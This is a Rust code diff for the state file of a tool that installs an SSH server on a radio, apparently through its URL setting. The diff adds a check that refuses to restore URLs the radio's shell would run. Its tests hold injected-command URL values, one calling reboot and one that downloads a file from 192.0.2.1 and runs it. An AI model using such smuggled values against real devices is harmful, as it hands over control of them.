@@ -8,7 +8,7 @@
 //! renamed into place), the file mode is 600 on Unix, and the state directory
 //! is created with mode 700.
 
-use std::fs::{self, DirBuilder, OpenOptions};
+use std::fs::{self, OpenOptions};
 use std::io::{ErrorKind, Write as _};
 use std::net::Ipv4Addr;
 use std::path::{Path, PathBuf};
@@ -20,7 +20,7 @@ use serde_json::{Map, Value, json};
 
 use crate::error::{Error, Result};
 use crate::key::SshKey;
-use crate::url::{UrlSlot, factory_url, field_problem, is_payload};
+use crate::url::{UrlSlot, factory_url, field_problem, is_payload, runs_commands};
 
 /// The version field read before the full state shape.
 #[derive(Deserialize)]
@@ -38,6 +38,8 @@ pub struct RadioRecord {
     pub firmware: String,
     /// The radio type reported by the radio, for example `K,2,1`.
     pub radio_type: String,
+    /// The radio's serial number, when known.
+    pub serial_number: Option<String>,
     /// The radio's IPv4 address, when known.
     pub ip: Option<Ipv4Addr>,
     /// The radio's WLAN MAC address, when known.
@@ -50,7 +52,7 @@ pub struct UrlRecord {
     /// Where the radio keeps the URL.
     #[serde(flatten)]
     pub slot: UrlSlot,
-    /// The URL from before the install.
+    /// The URL from before the install, or one that the user has stored since.
     pub original: String,
     /// The payload that the radio can hold. `None` once the original URL is
     /// back.
@@ -58,13 +60,37 @@ pub struct UrlRecord {
 }
 
 impl UrlRecord {
-    /// The change that puts the original URL back.
+    /// The change that puts the original URL back, or the factory URL when
+    /// [`Self::refused`] says why the original one stays out.
     ///
     /// # Errors
     ///
     /// Returns [`Error::Value`] when the radio does not take it.
     pub fn put_back(&self) -> Result<Change> {
-        self.slot.change(&self.original)
+        self.slot.change(self.restorable())
+    }
+
+    /// The URL that [`Self::put_back`] stores.
+    pub(crate) fn restorable(&self) -> &str {
+        if runs_commands(&self.original) {
+            factory_url()
+        } else {
+            &self.original
+        }
+    }
+
+    /// Why the original URL does not go back, for the user. `None` when it does.
+    ///
+    /// The radio's shell can run a part of a URL with a sign such as `;`, `&` or
+    /// a space. An install refuses to replace one, but version 0.1.1 did not.
+    #[must_use]
+    pub fn refused(&self) -> Option<String> {
+        runs_commands(&self.original).then(|| {
+            format!(
+                "The radio's shell can run a part of the original URL, so the factory URL takes its place in the {}. The original one was {:?}; tmd750-repl can store it",
+                self.slot, self.original
+            )
+        })
     }
 }
 
@@ -93,12 +119,14 @@ pub struct State {
     pub other_lists_backup: Option<String>,
     /// Backup files saved on the laptop.
     pub backup_files: Vec<String>,
-    /// Files installed on the radio.
+    /// Files of an install on the radio, on record before they are written there.
     pub installed_files: Vec<String>,
-    /// The backup directory on the radio's overlay, when one was created.
-    pub p19_backup_dir: Option<String>,
-    /// The original `/etc/passwd` text, when it was saved.
+    /// `/etc/passwd` from before the first install, when that is known.
     pub original_passwd: Option<String>,
+    /// The start script of the panel program from before the first install, when
+    /// that is known. Its path is [`HEAD_PROFILE`](crate::overlay::HEAD_PROFILE).
+    #[serde(default)]
+    pub original_head_profile: Option<String>,
     /// Files that did not exist before the install and were added.
     pub added_files: Vec<String>,
     /// The SSH host key fingerprint, when known.
@@ -264,9 +292,9 @@ impl State {
 
     /// The state of an install that begins on `radio`.
     ///
-    /// The radio's IPv4 and MAC address and the backups come from `previous`,
-    /// the state of an earlier install. What that one installed is left out,
-    /// because this install does it again.
+    /// What `previous`, the state of an earlier install, says of the radio stays
+    /// until a step of this install replaces it. That includes the key and the
+    /// port of the SSH server while the files of the earlier install are there.
     ///
     /// # Errors
     ///
@@ -278,13 +306,14 @@ impl State {
         ssh_port: u16,
         url: UrlRecord,
     ) -> Result<Self> {
-        let state = Self {
+        let mut state = Self {
             version: Self::VERSION,
             installed_at: timestamp(),
             radio: RadioRecord {
                 model: radio.model.to_string(),
                 firmware: radio.firmware.to_string(),
                 radio_type: radio.radio_type.to_string(),
+                serial_number: None,
                 ip: previous.and_then(|state| state.radio.ip),
                 mac: previous.and_then(|state| state.radio.mac.clone()),
             },
@@ -292,16 +321,54 @@ impl State {
             ssh_port: Some(ssh_port),
             public_key: key.public_key.clone(),
             url,
-            other_lists_backup: previous.and_then(|state| state.other_lists_backup.clone()),
-            backup_files: previous.map_or_else(Vec::new, |state| state.backup_files.clone()),
+            other_lists_backup: None,
+            backup_files: Vec::new(),
             installed_files: Vec::new(),
-            p19_backup_dir: None,
             original_passwd: None,
+            original_head_profile: None,
             added_files: Vec::new(),
             host_key_fingerprint: None,
         };
+        if let Some(previous) = previous {
+            state = Self {
+                installed_at: state.installed_at,
+                radio: state.radio,
+                url: state.url,
+                ..previous.clone()
+            };
+            if !state.is_installed() {
+                state.set_key(key);
+                state.ssh_port = Some(ssh_port);
+            }
+        }
         state.validate()?;
         Ok(state)
+    }
+
+    /// Whether the state names files of an install on the radio.
+    #[must_use]
+    pub const fn is_installed(&self) -> bool {
+        !(self.installed_files.is_empty() && self.added_files.is_empty())
+    }
+
+    /// Record the key that the radio accepts.
+    pub(crate) fn set_key(&mut self, key: &SshKey) {
+        self.key_path.clone_from(&key.private_path);
+        self.public_key.clone_from(&key.public_key);
+    }
+
+    /// Save this state in a state directory of its own inside `dir`, because the
+    /// state in `dir` is to be that of another radio. Returns the directory, which
+    /// is named after the MAC address.
+    ///
+    /// # Errors
+    ///
+    /// Returns the errors of [`Self::save`].
+    pub(crate) fn save_aside(&self, dir: &Path) -> Result<PathBuf> {
+        let mac = self.radio.mac.as_deref().unwrap_or("unknown");
+        let own_dir = dir.join(format!("radio-{}", mac.replace(':', "")));
+        self.save(&Self::path(&own_dir))?;
+        Ok(own_dir)
     }
 
     /// Clear the per-install fields after an uninstall.
@@ -311,8 +378,8 @@ impl State {
     pub fn clear_install_fields(&mut self) {
         self.installed_files.clear();
         self.added_files.clear();
-        self.p19_backup_dir = None;
         self.original_passwd = None;
+        self.original_head_profile = None;
         self.host_key_fingerprint = None;
     }
 }
@@ -410,7 +477,7 @@ pub fn ensure_dir(path: &Path) -> Result<()> {
     #[cfg(unix)]
     {
         use std::os::unix::fs::DirBuilderExt as _;
-        let mut builder = DirBuilder::new();
+        let mut builder = fs::DirBuilder::new();
         let _ = builder.recursive(true).mode(0o700);
         builder.create(path).map_err(|error| Error::IoPath {
             action: "could not create directory".to_owned(),
@@ -649,27 +716,72 @@ pub(crate) mod tests {
         assert!(state.installed_files.is_empty(), "no installed files yet");
     }
 
+    /// The state of a finished install, with an entry in every field.
+    pub(crate) fn installed_state() -> State {
+        let mut state = sample_state();
+        state.radio.ip = Some(Ipv4Addr::new(192, 168, 1, 42));
+        state.radio.mac = Some("aa:bb:cc:dd:ee:ff".to_owned());
+        state.key_path = PathBuf::from("/tmp/old");
+        state.public_key = "ssh-ed25519 OLD".to_owned();
+        state.ssh_port = Some(2222);
+        state.url.payload = None;
+        state.other_lists_backup = Some("old.d750".to_owned());
+        state.backup_files.push("old.d750".to_owned());
+        state.installed_files.push("/etc/old".to_owned());
+        state.added_files.push("/etc/shadow".to_owned());
+        state.original_passwd = Some("old".to_owned());
+        state.original_head_profile = Some("old script".to_owned());
+        state.host_key_fingerprint = Some("SHA256:old".to_owned());
+        state
+    }
+
     #[test]
-    fn a_later_install_keeps_only_the_addresses_and_the_backups() {
-        let mut previous = sample_state();
-        previous.radio.ip = Some(Ipv4Addr::new(192, 168, 1, 42));
-        previous.radio.mac = Some("aa:bb:cc:dd:ee:ff".to_owned());
-        previous.backup_files.push("old.d750".to_owned());
-        previous.other_lists_backup = Some("old.d750".to_owned());
-        previous.installed_files.push("/etc/old".to_owned());
-        previous.added_files.push("/etc/shadow".to_owned());
-        previous.p19_backup_dir = Some("/etc/dropbear.backup-old".to_owned());
-        previous.original_passwd = Some("old".to_owned());
-        previous.host_key_fingerprint = Some("SHA256:old".to_owned());
+    fn a_later_install_keeps_what_the_earlier_one_recorded() {
+        let mut previous = installed_state();
+        let state = begin(Some(&previous), "http://other.example/", "other payload").unwrap();
+        assert_eq!(state.url.original, "http://other.example/", "original URL");
+        assert_eq!(state.url.payload.as_deref(), Some("other payload"), "URL");
+        let expected = State {
+            installed_at: state.installed_at.clone(),
+            url: state.url.clone(),
+            ..previous.clone()
+        };
+        assert_eq!(state, expected, "the rest is what the radio has");
 
-        let mut expected = begin(None, "http://other.example/", "other payload").unwrap();
-        expected.radio.clone_from(&previous.radio);
-        expected.backup_files.clone_from(&previous.backup_files);
-        expected.other_lists_backup = Some("old.d750".to_owned());
+        previous.clear_install_fields();
+        let state = begin(Some(&previous), URL, "payload").unwrap();
+        assert!(!state.is_installed(), "nothing is installed");
+        assert_eq!(state.radio, previous.radio, "addresses");
+        assert_eq!(state.backup_files, ["old.d750"], "backups");
+        let fresh = sample_state();
+        assert_eq!(state.key_path, fresh.key_path, "the key of this install");
+        assert_eq!(state.public_key, fresh.public_key, "its public key");
+        assert_eq!(state.ssh_port, fresh.ssh_port, "its port");
+    }
 
-        let mut state = begin(Some(&previous), "http://other.example/", "other payload").unwrap();
-        state.installed_at.clone_from(&expected.installed_at);
-        assert_eq!(state, expected, "the rest begins anew");
+    #[test]
+    fn a_state_that_makes_room_for_another_radio_is_kept() {
+        let dir = tempdir().unwrap();
+        let state = installed_state();
+        let aside = state.save_aside(dir.path()).unwrap();
+        assert_eq!(aside, dir.path().join("radio-aabbccddeeff"), "directory");
+        let loaded = State::load(&State::path(&aside)).unwrap();
+        assert_eq!(loaded, state, "it is a state directory of its own");
+    }
+
+    #[test]
+    fn an_original_url_that_runs_commands_does_not_go_back() {
+        let mut url = sample_state().url;
+        assert_eq!(url.refused(), None, "a plain URL goes back");
+        assert_eq!(url.put_back().unwrap(), url.slot.change(URL).unwrap(), "it");
+
+        url.original = "http://example.test/x;reboot".to_owned();
+        let refused = url.refused().unwrap();
+        for part in ["http://example.test/x;reboot", "factory URL", "tmd750-repl"] {
+            assert!(refused.contains(part), "{part} is named: {refused}");
+        }
+        let factory = url.slot.change(factory_url()).unwrap();
+        assert_eq!(url.put_back().unwrap(), factory, "the factory URL does");
     }
 
     #[test]
@@ -712,8 +824,8 @@ pub(crate) mod tests {
         state
             .installed_files
             .push("/etc/dropbear/dropbear".to_owned());
-        state.p19_backup_dir = Some("/etc/dropbear.backup-20261225T170304Z".to_owned());
         state.original_passwd = Some("root:x:0:0:root:/home/root:/bin/sh\n".to_owned());
+        state.original_head_profile = Some("#APL\u{8d77}\u{52d5}\r\necho \"1\"\n".to_owned());
         state
             .added_files
             .push("/etc/ld.so.conf.d/armhf.conf".to_owned());
@@ -831,8 +943,8 @@ pub(crate) mod tests {
             },
             "backup_files": [],
             "installed_files": [],
-            "p19_backup_dir": null,
-            "original_passwd": null,
+            "original_passwd": "root:x:0:0:root:/home/root:/bin/sh\n",
+            "original_head_profile": "script\n",
             "added_files": [],
             "host_key_fingerprint": null,
             "unknown_field": true
@@ -852,6 +964,34 @@ pub(crate) mod tests {
             payload: None,
         };
         assert_eq!(state.url, url, "URL");
+        let passwd = state.original_passwd.as_deref();
+        assert_eq!(
+            passwd,
+            Some("root:x:0:0:root:/home/root:/bin/sh\n"),
+            "passwd"
+        );
+        let profile = state.original_head_profile.as_deref();
+        assert_eq!(profile, Some("script\n"), "the start script");
+    }
+
+    #[test]
+    fn a_state_of_version_0_2_0_loads_without_the_start_script() {
+        let dir = tempdir().unwrap();
+        let path = State::path(dir.path());
+        let state = installed_state();
+        state.save(&path).unwrap();
+        let text = fs::read_to_string(&path).unwrap();
+        let mut file: Map<String, Value> = serde_json::from_str(&text).unwrap();
+        let _script = file.remove("original_head_profile").unwrap();
+        let backup = "/etc/dropbear.backup-20261225T170304Z";
+        let _none = file.insert("p19_backup_dir".to_owned(), backup.into());
+
+        let loaded = load_text(&Value::Object(file).to_string()).unwrap();
+        let expected = State {
+            original_head_profile: None,
+            ..state
+        };
+        assert_eq!(loaded, expected, "the rest is there");
     }
 
     #[test]
@@ -875,7 +1015,7 @@ pub(crate) mod tests {
 
     #[test]
     fn version_1_with_a_payload_as_original_keeps_it_to_restore() {
-        let payload = "'http://old.example/x';. /tmp/p";
+        let payload = "'http://192.0.2.1:80/x';wget -qO /tmp/p http://192.0.2.1:80/p;. /tmp/p";
         let backups = [
             "/tmp/url-restore-state/url-write-1.d750",
             "/tmp/url-restore-state/url-restore-1.d750",
